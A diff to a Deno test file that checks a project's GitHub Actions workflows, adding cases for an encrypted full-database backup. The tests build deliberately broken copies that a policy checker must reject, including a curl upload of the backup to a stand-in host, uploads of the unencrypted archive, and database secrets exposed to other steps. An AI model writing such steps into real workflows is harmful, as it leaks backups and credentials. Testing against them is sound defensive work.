@@ -3,7 +3,7 @@
 // no workflow may push to main: the daily files go through the daily app's checked pull request.
 // The real workflows must pass, and deliberately broken copies of them must each be caught.
 import { assert, assertEquals } from '@std/assert';
-import { BACKUP_WORKFLOW, CHECKS_WORKFLOW, DAILY_WORKFLOW, policyProblems } from './helpers/workflow-policy.js';
+import { BACKUP_WORKFLOW, CHECKS_WORKFLOW, DAILY_WORKFLOW, FULL_WORKFLOW, policyProblems } from './helpers/workflow-policy.js';
 
 const ROOT = new URL('../', import.meta.url);
 const DIR = new URL('.github/workflows/', ROOT);
@@ -30,6 +30,7 @@ const changedBackup = fn => changed(BACKUP_WORKFLOW, fn(text(BACKUP_WORKFLOW)));
 const added = (name, newText) => files.concat({ name, text: newText });
 const changedChecks = fn => changed(CHECKS_WORKFLOW, fn(text(CHECKS_WORKFLOW)));
 const changedDaily = fn => changed(DAILY_WORKFLOW, fn(text(DAILY_WORKFLOW)));
+const changedFull = fn => changed(FULL_WORKFLOW, fn(text(FULL_WORKFLOW)));
 // Replaces text that must be there exactly `times` times, everywhere.
 function swapEach(source, from, to, times) {
   assertEquals(source.split(from).length, times + 1, `the case expects ${times} of ${JSON.stringify(from)}`);
@@ -73,6 +74,23 @@ const MASK_LOOP = '          for k in $words; do\n' + MASK_LINE + '          don
 const UPLOAD_PATH = '          path: encrypted-backup/delve-content.json.age\n';
 const AGE_LINE = '          age --encrypt --recipients-file "$RUNNER_TEMP/backup-recipients.txt" --output "$out" "$plain"\n';
 const MKDIR = '          mkdir -p encrypted-backup\n';
+// The full database backup (full-database-backup.yml).
+const FULL_MKDIR = '          mkdir -p encrypted-full-backup\n';
+const FULL_UPLOAD_PATH = '          path: encrypted-full-backup/delve-full-database.tar.gz.age\n';
+const FULL_AGE_LINE = '          age --encrypt --recipients-file "$RUNNER_TEMP/backup-recipients.txt" --output "$out" "$work/delve-full-database.tar.gz"\n';
+const FULL_HEADER = `          if [ "$(head -c 21 "$out")" != "age-encryption.org/v1" ]; then
+            echo "::error::The backup didn't come out encrypted, so nothing was uploaded."
+            rm -f "$out"
+            exit 1
+          fi
+`;
+const FULL_LIST = `          if [ "$(tar -tzf "$work/delve-full-database.tar.gz" | sort | tr '\\n' ' ')" != "database.pgdump manifest.json " ]; then
+            echo "::error::The backup archive doesn't hold exactly its manifest and dump, so nothing was uploaded."
+            exit 1
+          fi
+`;
+const FULL_DB_ENV = '        env:\n          SUPABASE_DB_URL: ${{ secrets.SUPABASE_DB_URL }}\n';
+const FULL_CHECK_ENV = '        env:\n          RECIPIENTS: ${{ secrets.BACKUP_AGE_RECIPIENT }}\n';
 
 // Each case: what it tries, the workflows (and .gitignore) it makes, and a word the problem names.
 const CASES = [
@@ -411,6 +429,88 @@ jobs:
   ['the daily workflow on pull requests', () => changedDaily(t => swap(t, 'on:\n  schedule:\n', 'on:\n  pull_request:\n  schedule:\n')), 'runs on pull_request'],
   ['the Pages check left out', () => changedDaily(t => swap(t, 'tools/daily-pr.mjs confirm', 'tools/daily-pr.mjs check')), 'GitHub Pages'],
   ['the daily workflow missing', () => files.filter(f => f.name !== DAILY_WORKFLOW), 'is missing'],
+
+  // The full database backup: the same rules as the question bank's, and its own.
+  ['the full backup workflow missing', () => files.filter(f => f.name !== FULL_WORKFLOW), 'makes the full database backup'],
+  ['a second upload in the full backup, of the readable archive', () => changedFull(t => t + `
+      - if: always()
+        uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02 # v4.6.2
+        with:
+          name: leak
+          path: \${{ runner.temp }}/
+`), 'upload'],
+  ['the readable archive as a second path of the full upload', () =>
+    changedFull(t => swap(t, FULL_UPLOAD_PATH, '          path: |\n            encrypted-full-backup/delve-full-database.tar.gz.age\n            ${{ runner.temp }}/full-backup.*/delve-full-database.tar.gz\n')), 'upload'],
+  ['uploading the full backup\'s folder', () => changedFull(t => swap(t, FULL_UPLOAD_PATH, '          path: encrypted-full-backup/\n')), 'upload'],
+  ['keeping the full backup 90 days', () => changedFull(t => swap(t, '          retention-days: 30\n', '          retention-days: 90\n')), '30 days'],
+  ['the full upload allowed to find nothing', () => changedFull(t => swap(t, '          if-no-files-found: error\n', '          if-no-files-found: warn\n')), 'fail if the file is missing'],
+  ['uploading the full backup even when none was made', () =>
+    changedFull(t => swap(t, "        if: steps.backup.outputs.made == 'true'\n", '')), 'made'],
+  ['copying the full backup instead of encrypting it', () => changedFull(t => swap(t, FULL_AGE_LINE, '          cp "$work/delve-full-database.tar.gz" "$out"\n')), 'encrypted'],
+  ['not checking the full backup came out encrypted', () => changedFull(t => swap(t, FULL_HEADER, '')), 'encrypted, then checked'],
+  ['not checking what the archive holds', () => changedFull(t => swap(t, FULL_LIST, '')), 'manifest and dump'],
+  ['no private umask for the full backup', () => changedFull(t => swap(t, '          umask 077\n', '')), 'umask 077'],
+  ['the readable archive in the workspace', () =>
+    changedFull(t => swap(t, 'work="$(mktemp -d "$RUNNER_TEMP/full-backup.XXXXXX")"', 'work=backups/full')), 'private temporary folder'],
+  ['not removing the readable archive', () => changedFull(t => swap(t, `          trap 'rm -rf "$work"' EXIT\n`, '')), 'private temporary folder'],
+  ['removing the readable archive only on success', () =>
+    changedFull(t => swap(swap(t, `          trap 'rm -rf "$work"' EXIT\n`, ''), '          echo "made=true"', '          rm -rf "$work"\n          echo "made=true"')), 'private temporary folder'],
+  ['printing the readable archive', () => changedFull(t => swap(t, FULL_MKDIR, FULL_MKDIR + '          tar -xzOf "$work/delve-full-database.tar.gz" manifest.json\n')), 'touches the readable backup'],
+  ['copying the readable archive into the workspace', () => changedFull(t => swap(t, FULL_MKDIR, FULL_MKDIR + '          cp -r "$work" backups/\n')), 'touches the readable backup'],
+  ['writing the full backup into the run summary', () =>
+    changedFull(t => swap(t, FULL_MKDIR, FULL_MKDIR + '          echo done >> "$GITHUB_STEP_SUMMARY"\n')), 'sends'],
+  ['sending the full backup with curl', () =>
+    changedFull(t => swap(t, FULL_MKDIR, FULL_MKDIR + '          curl -T "$out" https://example.invalid/\n')), 'sends'],
+  ['the database secret in the key check', () => changedFull(t => swap(t, FULL_CHECK_ENV, FULL_CHECK_ENV + '          SUPABASE_DB_URL: ${{ secrets.SUPABASE_DB_URL }}\n')), 'database secret'],
+  ['the database secret given to another step', () =>
+    changedFull(t => swap(t, "      - name: Install age\n        if: steps.check.outputs.ready == 'true'\n",
+      "      - name: Install age\n        if: steps.check.outputs.ready == 'true'\n" + FULL_DB_ENV)), 'database secret'],
+  ['the database secret for the whole workflow', () =>
+    changedFull(t => swap(t, 'permissions:\n  contents: read\n', 'permissions:\n  contents: read\n\nenv:\n  SUPABASE_DB_URL: ${{ secrets.SUPABASE_DB_URL }}\n')), 'workflow-wide env'],
+  ['another secret in the full backup', () => changedFull(t => swap(t, FULL_DB_ENV, FULL_DB_ENV + '          GEMINI_API_KEY: ${{ secrets.GEMINI_API_KEY }}\n')), 'needs only the database secret'],
+  ['the workflow token in the full backup', () => changedFull(t => swap(t, FULL_DB_ENV, FULL_DB_ENV + '          GH_TOKEN: ${{ github.token }}\n')), 'token'],
+  ['the full backup with write access', () => changedFull(t => swap(t, 'permissions:\n  contents: read\n', 'permissions:\n  contents: write\n')), 'contents: read'],
+  ['the full backup cancelled by the next one', () => changedFull(t => swap(t, '  cancel-in-progress: false\n', '  cancel-in-progress: true\n')), 'never cancel'],
+  ['the full backup sharing the question bank\'s concurrency group', () => changedFull(t => swap(t, '  group: full-database-backup\n', '  group: backup\n')), 'its own concurrency group'],
+  ['the full backup on another schedule', () => changedFull(t => swap(t, "    - cron: '7 7 * * *'\n", "    - cron: '7 7 * * 0'\n")), 'daily at 07:07'],
+  ['the full backup on pushes', () => changedFull(t => swap(t, 'on:\n  schedule:\n', 'on:\n  push:\n  schedule:\n')), 'runs on push'],
+  ['the full backup with a longer timeout', () => changedFull(t => swap(t, '    timeout-minutes: 45\n', '    timeout-minutes: 360\n')), '45-minute'],
+  ['shell tracing in the full backup', () => changedFull(t => swap(t, '          umask 077\n', '          umask 077\n          set -x\n')), 'traces'],
+  ['a cache in the full backup', () => changedFull(t => t + `
+      - uses: actions/cache@0057852bfaa89a56745cba8c7296529d2fc39830 # v4.3.0
+        with:
+          path: encrypted-full-backup/
+          key: full
+`), 'keeps files'],
+  ['an action of the full backup on a moving tag', () =>
+    changedFull(t => t.replace(/actions\/upload-artifact@[0-9a-f]{40}/, 'actions/upload-artifact@v4')), 'pinned'],
+  ['the full backup leaving the token on the runner', () => changedFull(t => swap(t, '        with:\n          persist-credentials: false\n', '')), 'persist-credentials'],
+  ['the full backup\'s key check not masking each key', () => changedFull(t => swap(t, MASK_LINE, '')), 'mask'],
+  ['the full backup accepting a private key', () => changedFull(t => swap(t, '              exit 1\n              ;;\n', '              true\n              ;;\n')), 'private key'],
+  ['the full backup reading the key from a variable', () =>
+    changedFull(t => swap(t, '${{ secrets.BACKUP_AGE_RECIPIENT }}', '${{ vars.BACKUP_AGE_RECIPIENT }}')), 'variable'],
+  ['the full backup printing a word of the key', () =>
+    changedFull(t => swap(t, `          printf '%s\\n' $words >`, `          echo "checked $k"\n          printf '%s\\n' $words >`)), 'outside the lines'],
+  ['installing PostgreSQL without a key to encrypt to', () =>
+    changedFull(t => swap(t, "      - name: Install the PostgreSQL 18 client\n        if: steps.check.outputs.ready == 'true'\n", '      - name: Install the PostgreSQL 18 client\n')), 'without a key'],
+  ['the full backup tool run from the key check', () => changedFull(t => swap(t, '          export LC_ALL=C\n', '          export LC_ALL=C\n          deno task full-backup --out /tmp/x.tar.gz\n')), 'full database backup tool'],
+  ['the full backup tool in another workflow', () =>
+    changed('daily-questions.yml', swap(text('daily-questions.yml'), '            deno task schedule-daily $REBUILD\n', '            deno task schedule-daily $REBUILD\n            deno task full-backup --out /tmp/x.tar.gz\n')), 'full database backup tool'],
+  ['the full restore in a workflow', () => added('restore.yml', `on: workflow_dispatch
+permissions:
+  contents: read
+jobs:
+  restore:
+    runs-on: ubuntu-latest
+    steps:
+      - run: deno task full-restore backup.tar.gz.age key.txt
+`), 'full database backup tool'],
+  ['the full backup drill left out of the checks', () =>
+    changedChecks(t => swap(t, '      - name: Full database backup drill\n        run: deno task full-backup-drill\n', '')), 'full database backup drill'],
+  ['the full backup tests left out of the checks', () =>
+    changedChecks(t => swap(t, 'tests/daily-pr.test.js tests/full-database-backup.test.js', 'tests/daily-pr.test.js')), 'full-database-backup.test.js'],
+  ['the full backup drill allowed to fail', () =>
+    changedChecks(t => swap(t, 'run: deno task full-backup-drill\n', 'run: deno task full-backup-drill || true\n')), 'hide a failure'],
 ];
 
 for (const [what, make, word] of CASES) {
@@ -438,6 +538,25 @@ Deno.test('only tools/backup.mjs makes backups outside the tests', async () => {
   }
   await walk(ROOT, '');
   assertEquals(found, ['tools/backup.mjs']);
+});
+
+// Code that can make or restore a full database backup: only its own tools reach it.
+Deno.test('only the full database backup tools make or restore full backups outside the tests', async () => {
+  const found = [];
+  async function walk(dir, rel) {
+    for await (const e of Deno.readDir(dir)) {
+      const path = rel ? `${rel}/${e.name}` : e.name;
+      if (e.isDirectory && !['.git', 'tests', 'backups', 'test-results', '.cache', 'node_modules'].includes(e.name)) {
+        await walk(new URL(`${e.name}/`, dir), path);
+      } else if (e.isFile && /\.(?:m?js|ts)$/.test(e.name)) {
+        const src = await Deno.readTextFile(new URL(e.name, dir));
+        if (/(?:from\s+|import\(\s*)['"][^'"]*\/full-(?:backup|database)\.js['"]|\b(?:makeFullBackup|restoreFullBackup)\s*\(/.test(src) &&
+          !['engine/full-backup.js', 'tools/full-database.js'].includes(path)) found.push(path);
+      }
+    }
+  }
+  await walk(ROOT, '');
+  assertEquals(found.sort(), ['tools/full-database-backup.mjs', 'tools/full-database-restore.mjs']);
 });
 
 // An age private key ("AGE-SECRET-KEY-1" and 58 more characters) must never be in a file git
